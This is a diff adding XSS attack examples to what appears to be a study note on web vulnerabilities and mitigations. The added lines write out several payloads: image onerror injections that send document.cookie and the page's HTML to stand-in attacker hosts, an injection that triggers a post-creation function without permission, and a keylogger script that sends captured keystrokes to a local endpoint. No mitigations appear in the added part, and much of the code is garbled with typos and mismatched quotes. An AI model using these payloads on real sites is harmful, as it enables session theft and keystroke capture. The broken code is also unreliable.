@@ -29,4 +29,31 @@ Vulnerabilities & Mitigations
 1. Stealing critical information
 1. Phishing Attack
 
+* injection --> ?name=<img src=\"does-not-exist\" onerror=\"var img=socument.createElement"; img.src=`http://127.0.0.1:5501/cookie?data=${document.cookie}`; document.querySelector{\'body\').appendChild(img);\">
 
+* attackers end point `http://127.0.0.1:5501/cookie?data=${document.cookie}`; 
+
+* UNAUTHORIZED ACCESS
+suppose we have utility function where we take title and description you can trigger this function
+?name=<img src="error.gif" onerror="createPost('HACK_TITLE', 'HACK_DESCRIPTION');"/>
+
+* Capturing keystrokes- all the keystrokes are captured
+`var timeout;
+var buffer=";
+document.querySelector('body`).addEventListener('keypress', function(event){
+if (event.which !==0){
+clearTimeout9timeout);
+buffer +=String.fromCharCode(event.which);
+timeout = setTimeout(function(){
+var xhr = new XMLHttpRequest();
+var uri = `http://localhost:3001/keys?data=` + encodeURIComponent(buffer);
+xhr.open('GET, uri);
+xor.send();
+buffer=";
+}, 400);
+}
+});`
+
+* Stealing the critical information
+<img src="empty.gif" onerror="var mycookie=document.document.cookie;
+new Image().src=`https://example.com/fakepage.php?output=${document.body.innerHTML}`;"/>
